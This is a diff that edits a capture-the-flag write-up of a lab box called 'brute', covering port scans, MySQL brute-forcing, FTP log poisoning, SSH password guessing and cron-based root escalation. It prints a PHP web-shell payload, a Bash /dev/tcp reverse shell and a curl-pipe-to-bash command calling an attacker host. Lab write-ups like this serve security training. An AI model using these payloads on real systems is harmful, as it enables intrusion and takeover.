@@ -1,4 +1,3 @@
-
 +++
 title = "brute"
 date = 2024-10-15T21:20:16
@@ -7,140 +6,142 @@ tags = ["bruteforce", "log poisoning"]
 +++
 
 
-Recon : 
-a quick ping to verify the target is up. ![2024-02-03_20-15.png](/images/2024-02-03_20-15.png)
+## Reconnaissance
+An ICMP response confirmed that the target was reachable. ![2024-02-03_20-15.png](/images/2024-02-03_20-15.png)
 
-the target is up, will run a quick rust scan on the target to find open ports. 
+I used RustScan for port discovery.
 
 ![2024-02-03_22-14.png](/images/2024-02-03_22-14.png)
 
-4 open ports, 21,22,80,3306
+Ports `21`, `22`, `80`, and `3306` were open.
 
-will run nmap scan to identify the services and versions running on those ports. 
+I followed up with Nmap service and version detection.
+
 ![2024-02-03_22-17.png](/images/2024-02-03_22-17.png)
 
-the results shows FTP, SSH AND HTTP and MYSQL and their respective versions.
+The results identified FTP, SSH, HTTP, and MySQL.
 
-Enumeration: 
+## Enumeration
 
-Started enumeration with the ftp server, will attempt to login with an anonymous user. 
+I tested anonymous FTP access.
+
 ![2024-02-03_20-27.png](/images/2024-02-03_20-27.png)
 
-Seems like, it does not permit anonymous login, will go back to that, will continue further enumeration with the web server running on port 80. Visiting the site on the web browser shows a simple login portal with username and password field. Viewed the source code, enumerated more and did not get anything. Also attempted couple of some default credentials. Were all futile. 
+Anonymous FTP login failed. The HTTP service presented a login form; source inspection and common credentials did not provide access.
 
-Also, i could try to bruteforce different services, but there are no usernames yet. Further enumeration to my mysql server, attempt to bruteforce mysql with hydra was successful atleast for now until credentials confirmed correct.
+I tested the MySQL service with Hydra. It returned candidate credentials, which I verified with a direct login.
 
 ![2024-02-03_22-21.png](/images/2024-02-03_22-21.png)
 
-Now, will login with the credentials. 
+I tested the candidate credentials against MySQL.
 
 
 ![2024-02-03_22-24.png](/images/2024-02-03_22-24.png)
 
-and it was successful. 
+The MySQL login succeeded.
 
-Further enumeration on the mysql server. 
+I enumerated the database contents.
 
 ![2024-02-03_22-27.png](/images/2024-02-03_22-27.png)
 
-after enumerating the database, got a username and a password hash, 
+A table contained a username and password hash.
 
-was able to crack the hash with john the ripper. ![2024-02-03_22-37.png](/images/2024-02-03_22-37.png)
+John the Ripper recovered the password. ![2024-02-03_22-37.png](/images/2024-02-03_22-37.png)
 
-Back to the web portal, will attempt the credentials.![2024-02-03_22-57.png](/images/2024-02-03_22-57.png)
+I used those credentials at the web login form.![2024-02-03_22-57.png](/images/2024-02-03_22-57.png)
 
-and it was successful. 
+and it was successful.
 
-There is an option to view log file which contains logs of attempted failed login to the ftp server. 
+The authenticated interface exposed a viewer for FTP login logs.
+
 ![2024-02-03_23-04.png](/images/2024-02-03_23-04.png)
 
-That seems like there might be log poisoining, since the site run on php.
+Because the application displayed FTP log entries, I tested whether PHP code in a username would be interpreted when the log was rendered.
 
-one way to find out, try!
-
-attempt to login to the ftp server again and use this php code that calls system function. 
+I supplied the following PHP as an FTP login value:
 
 ```txt
 <?php system($_GET['cmd']); ?>
 ```
 
 
-and try to view it in the website again. 
+I reopened the log viewer.
 
 ![2024-02-06_19-44.png](/images/2024-02-06_19-44.png)
 
-Now, there is response back and it seems the www-data is the current user running.  
+The response included command output identifying the process as `www-data`, confirming code execution in this lab.
 
-Further enumeration to get reverse shell, after confirming there is command execution, next is to get reverse shell with whatever method you prefer but i will create a payload `/bin/bash -i >& /dev/tcp/ip/port 0>&1` and save on local machine, create a simple python webserver to host the file, do not forget the netcat listener and run the following command with curl.
+I hosted a Bash callback script on the attacker machine, started a listener, and used the command execution path to fetch and run it.
 
-`curl url | bash` e.g curl http://ip/exploit | bash 
+The recorded invocation was equivalent to `curl http://<ATTACKER_IP>/exploit | bash`.
 
 ![2024-02-06_22-08_1.png](/images/2024-02-06_22-08_1.png)
 
-and there should be a connection back. 
+The payload initiated a callback.
 
 ![2024-02-06_22-08.png](/images/2024-02-06_22-08.png)
 
-further enumeration to escalate privileges to the user adrian. 
+## Access as Adrian
+I investigated the `adrian` account.
 
-Poking in user adrian home directory, there are files, but the user currently running do not have permission to view but can view .reminder which seems to be a type of rule which is best64 that can be used when generating wordlists using hashcat or johntheripper, then in the last part, it shows + exclamation which means for each generated word, there must be an exclamation mark at the end. Perhaps, can be used to bruteforce ssh or any other services. 
+A readable `.reminder` file suggested a base word, John the Ripper’s `best64` rule set, and an appended exclamation mark. I used that hint to build candidate SSH passwords.
 
-To generate the potential passwords, add the word ettubrute to a file then type this :
+I placed `ettubrute` in a wordlist and generated rule-based candidates.
 
-john -wordlist:adrian.txt -rules:best64 -stdout > potentials
+`john --wordlist=adrian.txt --rules=best64 --stdout > potentials`
 
 
 
 ![2024-02-06_22-37.png](/images/2024-02-06_22-37.png)
 
-Now, adding the exclamation marks. To save myself the stress, created a script in python that would do that. 
+A short Python script appended `!` to each candidate.
 
 ![2024-02-06_22-47.png](/images/2024-02-06_22-47.png)
 
-Now, attempting to bruteforce ssh with the potential passwords available.  
+I tested the candidates against SSH.
 
-After brute-forcing, finally got the password, 
+The test found a valid password.
 
 ![2024-02-06_23-11_1.png](/images/2024-02-06_23-11_1.png)
 
 
-now can proceed to login. 
+I authenticated over SSH as `adrian`.
 
 ![2024-02-06_23-11.png](/images/2024-02-06_23-11.png)
 
-Successfully logged in, now the user flag can be accessed. 
+The SSH session provided access to the user flag.
 
 ![2024-02-06_23-14.png](/images/2024-02-06_23-14.png)
 
-Now further enumeration to escalate privileges to the root user. 
+## Privilege escalation
 
-In the user adrian home directory, there are 2 files punch_in and punch_in.sh 
+The home directory contained `punch_in` and `punch_in.sh`.
 
-Let's do some analysis on it. 
+I inspected their contents and permissions.
 
-viewing both files, ![2024-02-06_23-28.png](/images/2024-02-06_23-28.png)
+The files are shown below. ![2024-02-06_23-28.png](/images/2024-02-06_23-28.png)
 
 ![2024-02-06_23-54.png](/images/2024-02-06_23-54.png)
 
-punch_in.sh file runs every minute and updates the punch_in file with current time. We have write permissions on punch_in and read-only permissions on punch_in.sh file.
+`punch_in.sh` updated `punch_in` every minute. The current user could write `punch_in` but could only read the script.
 
-Under FTP directory, there are some more files too.
+I also examined the FTP-related files.
 
 
 ![2024-02-07_00-07.png](/images/2024-02-07_00-07.png)
 
 
-it seems like, the script file under /FTP/files takes the last line of the punch_in file and executing it using /bin/sh  
-Using the punch_in file, since the current user has write permissions to it, can modify the permissions on any files
+A script under `/FTP/files` appeared to execute the last line of the writable `punch_in` file through `/bin/sh`. This created an execution path from a lower-privileged writable file.
 
-modify the punch_in file to have a reverse shell and set up a netcat listener. After that, will play the waiting game. 
+I placed a callback command in `punch_in` and started a Netcat listener.
 
 
 ![2024-02-07_17-56.png](/images/2024-02-07_17-56.png)
 
-and there is the reverse connection back and also the flag! 
+The scheduled execution produced a reverse connection and access to the final flag.
 
+## Outcome
 
-End. 
+MySQL credentials led to the web portal, FTP log inclusion yielded a shell, a password hint enabled SSH access as `adrian`, and a writable file consumed by a scheduled script provided the final escalation.
 
 
